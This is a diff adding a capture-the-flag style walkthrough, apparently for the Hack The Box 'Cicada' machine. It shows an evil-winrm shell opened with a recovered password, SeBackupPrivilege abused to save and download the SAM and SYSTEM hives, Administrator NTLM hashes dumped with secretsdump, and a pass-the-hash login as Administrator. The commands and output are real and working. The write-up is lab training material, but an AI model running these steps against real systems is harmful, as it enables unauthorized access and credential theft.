@@ -291,4 +291,145 @@ SMB         10.129.231.149  445    CICADA-DC        NETLOGON        READ        
 SMB         10.129.231.149  445    CICADA-DC        SYSVOL          READ            Logon server share 
 ````
 
-Oh my, we can read and write C: as emily. Spoiler, we can actually get user.txt from it, but let's try to access from evil-winrm
+Oh my, we can read and write C: as emily. Spoiler, we can actually get user.txt with an smbclient, but for now let's try to access the machine from evil-winrm:
+````
+└─$ evil-winrm -i 10.129.231.149 -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt'
+                                        
+Evil-WinRM shell v4.1
+                                        
+Info: Establishing connection to remote endpoint
+                                        
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents> whoami
+cicada\emily.oscars
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents> type ..\desktop\user.txt
+7a81fd440e88190175b411a5f77836f3
+````
+
+Ok, now that we have remote shell, let's go for privilege escalation. Before, we found a document that said that emily had something to do with backups, let's try to confirm it by checking it's privileges with whoami /priv. This lists the privileges associated with that user's security token. In other words, what the user can do, and if his right to do that is enabled:
+````
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents> whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== =======
+SeBackupPrivilege             Back up files and directories  Enabled
+SeRestorePrivilege            Restore files and directories  Enabled
+SeShutdownPrivilege           Shut down the system           Enabled
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
+````
+
+The most interesting privilege here is SeBackupPrivilege. Users that have this privilege can access and read files which have ACL's (Access Control Lists) that would put them out of reach for lower privilege users. But users that have this provilege can access these files for the sake of creating system backups. We are going to explore this by creating backups of SAM and SYSTEM, downloading to our kali and them dumping the user hash for Administrator.
+
+First use the command 'reg save hklm\sam sam' and them 'reg save hklm\system system'. This'll create backups of the sam and system hives. Hives are binary data files that directly belong to windows registry. SAM (Security Account Manager) is a Windows database responsible for storing security information belonging to accounts, groups and other objects that are inside the machine. SAM contains NTLM hashes inside itself. An NTLM hash is a cryptographic representation of a password used in Windows authentication flows. It can sometimes be reused to authenticate without knowing the password itself. The SYSTEM hive is responsible for storing windows configurations, we need it to be able to access the Administrator NTLM hash that is inside SAM. Reg is the tool that allows us to interact with Windows registry to save the hives as backups.
+
+First save the hives to the documents folder:
+````
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\documents> reg save hklm\sam sam
+The operation completed successfully.
+
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\documents> reg save hklm\system system
+The operation completed successfully.
+
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\documents> dir
+
+
+    Directory: C:\Users\emily.oscars.CICADA\documents
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         12/9/2026  12:44 PM          49152 sam
+-a----         12/9/2026  12:44 PM       18558976 system
+````
+
+I was able to download sam using evil-winrm, but not system:
+````
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\documents> download sam
+                                        
+Info: Downloading C:\Users\emily.oscars.CICADA\documents\sam to sam
+                                        
+Info: Download successful!
+````
+
+But not the system hive:
+````
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\documents> download system
+                                        
+Info: Downloading C:\Users\emily.oscars.CICADA\documents\system to system
+                                        
+Error: Download failed. Check filenames or paths: uninitialized constant WinRM::FS::FileManager::EstandardError
+````
+
+We are going to switch to another tool: evil-winrm-py. To make this work, I had to create a python venv:
+````
+python -m venv venv
+````
+Then I installed the evil-winrm-py inside this venv:
+````
+python -m pip install --upgrade pip
+python -m pip install --upgrade evil-winrm-py
+````
+
+Make sure then to use the version of evil-winrm-py that was installed inside the venv:
+````
+~/tools/evil-winrm-venv/bin/evil-winrm-py -i 10.129.231.149 -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt'
+````
+Now try and download system:
+````
+└─$ ~/tools/evil-winrm-venv/bin/evil-winrm-py -i 10.129.231.149 -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt'
+          _ _            _                             
+  _____ _(_| |_____ __ _(_)_ _  _ _ _ __ ___ _ __ _  _ 
+ / -_\ V | | |___\ V  V | | ' \| '_| '  |___| '_ | || |
+ \___|\_/|_|_|    \_/\_/|_|_||_|_| |_|_|_|  | .__/\_, |
+                                            |_|   |__/  v1.7.0
+
+[*] Connecting to '10.129.231.149:5985' as 'emily.oscars'
+evil-winrm-py PS C:\Users\emily.oscars.CICADA\Documents> dir
+
+
+    Directory: C:\Users\emily.oscars.CICADA\Documents
+
+
+Mode                 LastWriteTime         Length Name                                                                  
+----                 -------------         ------ ----                                                                  
+-a----         12/9/2026  12:44 PM          49152 sam                                                                   
+-a----         12/9/2026  12:44 PM       18558976 system                                                                
+
+
+evil-winrm-py PS C:\Users\emily.oscars.CICADA\Documents> download system
+Downloading C:\Users\emily.oscars.CICADA\Documents\system: 17.8MB [02:04, 150kB/s]                                                                                                                                                         
+[+] File downloaded successfully
+````
+
+Good, now for the last step we jsut need to dump the hashes from SAM:
+````
+└─$ impacket-secretsdump -sam sam -system system LOCAL
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Target system bootKey: 0x3c2b033757a49110a9ee680b46e8d620
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b87e7c93a3e8a0ea4a581937016f341:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+[*] Cleaning up... 
+````
+
+Good, now we can login via evil-winrm passing the hash as password:
+````
+└─$ evil-winrm -i 10.129.231.149 -u administrator -H '2b87e7c93a3e8a0ea4a581937016f341'
+                                        
+Evil-WinRM shell v4.1
+                                        
+Info: Establishing connection to remote endpoint
+                                        
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\Administrator\Documents> whoami
+cicada\administrator
+````
+
+And we have shell as Administrator.
+
